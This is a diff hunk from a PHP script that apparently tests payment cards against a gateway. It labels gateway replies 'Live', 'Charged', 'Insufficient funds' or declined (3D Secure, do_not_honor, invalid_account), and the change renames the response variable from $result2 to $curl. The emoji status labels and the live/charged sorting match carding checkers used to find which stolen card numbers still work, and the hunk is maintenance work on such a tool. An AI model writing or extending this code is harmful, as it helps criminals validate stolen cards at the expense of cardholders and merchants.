@@ -400,16 +400,16 @@ $response = "Charged 🟩";
 }elseif (strpos($error, "Error: La tarjeta tiene fondos insuficientes. Intenta con otra tarjeta o método de pago.")){ 
 $status = "Live🟩";
 $response = "Insufficient funds 🟩";
-}elseif (strpos($result2, "three_d_secure_2_source") ||(strpos($result2,'three_d_secure_redirect'))){ 
+}elseif (strpos($curl, "three_d_secure_2_source") ||(strpos($curl,'three_d_secure_redirect'))){ 
 $status = "[ DECLINED 🔴 ]";
 $response = "3D Card.❌";
-}elseif (strpos($result2, "Your card does not support this type of purchase")){ 
+}elseif (strpos($curl, "Your card does not support this type of purchase")){ 
 $status = "[ DECLINED 🔴 ]";
 $response = "Your card does not support this type of purchase🟥";
-}elseif (strpos($result2, "do_not_honor")){ 
+}elseif (strpos($curl, "do_not_honor")){ 
 $status = "[ DECLINED 🔴 ]";
 $response = "do_not_honor";
-}elseif (strpos($result2, "invalid_account")){ 
+}elseif (strpos($curl, "invalid_account")){ 
 $status = "[ DECLINED 🔴 ]";
 $response = "invalid_account";
 }else{
